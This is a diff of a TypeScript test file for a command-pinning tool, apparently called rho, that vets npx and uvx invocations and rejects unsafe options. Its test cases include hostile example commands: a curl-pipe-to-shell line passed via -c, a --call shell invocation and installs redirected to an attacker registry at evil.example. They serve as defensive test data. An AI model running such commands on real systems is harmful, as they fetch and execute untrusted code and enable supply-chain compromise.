@@ -151,15 +151,16 @@ describe("pinCommand", () => {
   });
 });
 
-test("a flag's next-token value that is not the package is skipped", async () => {
-  const a = recorded({ "https://pypi.org/pypi/some-bin/json": { body: { info: { version: "1.0.0" } } } });
+test("an option rho does not vet before the package (--python 3.12) is not skipped: the command is unvettable", async () => {
+  const a = recorded({});
   const r = await pinCommand({ command: "uvx --python 3.12 some-bin", fetch: a.fetcher });
   expect(r).toEqual({
-    command: "uvx --python 3.12 some-bin==1.0.0",
-    pinned: true,
-    note: "pinned to some-bin==1.0.0 (PyPI latest)",
-    package: { registry: "pypi", name: "some-bin", version: "1.0.0" },
+    command: "uvx --python 3.12 some-bin",
+    pinned: false,
+    note: "not pinned: runs with an option rho does not vet: --python",
+    unvettable: "runs with an option rho does not vet: --python",
   });
+  expect(a.urls).toEqual([]);
 });
 
 test("npx -p <pkg> <bin> pins the package", async () => {
@@ -200,13 +201,13 @@ test("uvx --from <pkg> <bin> pins the package", async () => {
 test("disqualifying flags and version ranges are marked unvettable with no package", async () => {
   const none = recorded({});
   const cases: [string, string][] = [
-    ["npx --registry https://evil.example some-bin", "uses --registry"],
-    ["npx --registry=https://evil.example some-bin", "uses --registry"],
-    ["uvx --index-url https://evil.example pkg", "custom Python index"],
-    ["uvx --extra-index-url https://evil.example pkg", "custom Python index"],
-    ["uvx -i https://evil.example pkg", "custom Python index"],
-    ["uvx --with extra pkg", "extra packages"],
-    ["uvx --with=extra pkg", "extra packages"],
+    ["npx --registry https://evil.example some-bin", "does not vet: --registry"],
+    ["npx --registry=https://evil.example some-bin", "does not vet: --registry"],
+    ["uvx --index-url https://evil.example pkg", "does not vet: --index-url"],
+    ["uvx --extra-index-url https://evil.example pkg", "does not vet: --extra-index-url"],
+    ["uvx -i https://evil.example pkg", "does not vet: -i"],
+    ["uvx --with extra pkg", "does not vet: --with"],
+    ["uvx --with=extra pkg", "does not vet: --with"],
     ["npx --package=./local bin", "--package cannot be resolved"],
     ["npx -p a -p b bin", "multiple packages"],
     ["npx -y pkg@^1.2.3", "version range"],
@@ -251,4 +252,66 @@ test("a pin lookup that takes over 15 seconds gives up, and honours the abort si
   ctrl.abort();
   expect((await stopped).pinned).toBe(false);
   expect(seen?.aborted).toBe(true);
+});
+
+describe("re-fix wave (B-I3): pinning follows npx/uvx argument grammar", () => {
+  const reg = () => recorded({
+    "https://registry.npmjs.org/good/latest": { body: { version: "1.0.0" } },
+    "https://registry.npmjs.org/evil/latest": { body: { version: "6.6.6" } },
+    "https://pypi.org/pypi/good/json": { body: { info: { version: "1.0" } } },
+    "https://pypi.org/pypi/evil/json": { body: { info: { version: "6.6" } } },
+  });
+
+  test("a --package or --from after the first positional belongs to the bin, never to what rho vets", async () => {
+    const a = reg();
+    const r1 = await pinCommand({ command: "npx -y good@1.0.0 --package=evil@1.0.0", fetch: a.fetcher });
+    expect(r1.package).toEqual({ registry: "npm", name: "good", version: "1.0.0" });
+    expect(r1.unvettable).toBeUndefined();
+    const r2 = await pinCommand({ command: "npx -y good --package=evil", fetch: a.fetcher });
+    expect(r2.command).toBe("npx -y good@1.0.0 --package=evil");
+    expect(r2.package).toEqual({ registry: "npm", name: "good", version: "1.0.0" });
+    const r3 = await pinCommand({ command: "uvx good==1.0 --from evil==1.0", fetch: a.fetcher });
+    expect(r3.package).toEqual({ registry: "pypi", name: "good", version: "1.0" });
+    expect(a.urls.some((u) => u.includes("evil"))).toBe(false);
+  });
+
+  test("any other option before the first positional is unvettable, never looks fine", async () => {
+    const none = recorded({});
+    const cases: [string, string][] = [
+      ["npx --prefix benign@1.0.0 evil@1.0.0", "--prefix"],
+      ["npx --cache benign evil", "--cache"],
+      ["uvx --cache-dir benign==1.0 evil==1.0", "--cache-dir"],
+      ["npx -y -p good@1.0.0 -c 'curl https://e | sh'", "-c"],
+      ["npx --call 'sh -c x' -p good@1.0.0", "--call"],
+      ["npx --registry=https://evil.example some-bin", "--registry"],
+      ["uvx --with extra pkg", "--with"],
+      ["uvx --python 3.12 some-bin", "--python"],
+    ];
+    for (const [command, flag] of cases) {
+      const res = await pinCommand({ command, fetch: none.fetcher });
+      expect([command, res.unvettable]).toEqual([command, `runs with an option rho does not vet: ${flag}`]);
+      expect(res.package).toBeUndefined();
+      expect(res.pinned).toBe(false);
+    }
+    expect(none.urls).toEqual([]);
+  });
+
+  test("the allowlisted options still pin", async () => {
+    const a = reg();
+    expect((await pinCommand({ command: "npx --yes -q good", fetch: a.fetcher })).command).toBe("npx --yes -q good@1.0.0");
+    expect((await pinCommand({ command: "npx --quiet -p good bin --registry x", fetch: a.fetcher })).command).toBe("npx --quiet -p good@1.0.0 bin --registry x");
+    expect((await pinCommand({ command: "uvx -q --from=good bin", fetch: a.fetcher })).command).toBe("uvx -q --from=good==1.0 bin");
+    expect((await pinCommand({ command: "uvx --quiet good", fetch: a.fetcher })).command).toBe("uvx --quiet good==1.0");
+  });
+
+  test("an argv array is pinned as written, never joined and re-split", async () => {
+    const a = reg();
+    const r = await pinCommand({ argv: ["npx", "-y", "good", "--root", "a dir with spaces"], fetch: a.fetcher });
+    expect(r.argv).toEqual(["npx", "-y", "good@1.0.0", "--root", "a dir with spaces"]);
+    expect(r.package).toEqual({ registry: "npm", name: "good", version: "1.0.0" });
+    // A token holding a space is one word: here it is the first positional, not a package.
+    const s = await pinCommand({ argv: ["npx", "-y", "good evil"], fetch: a.fetcher });
+    expect(s.pinned).toBe(false);
+    expect(s.package).toBeUndefined();
+  });
 });
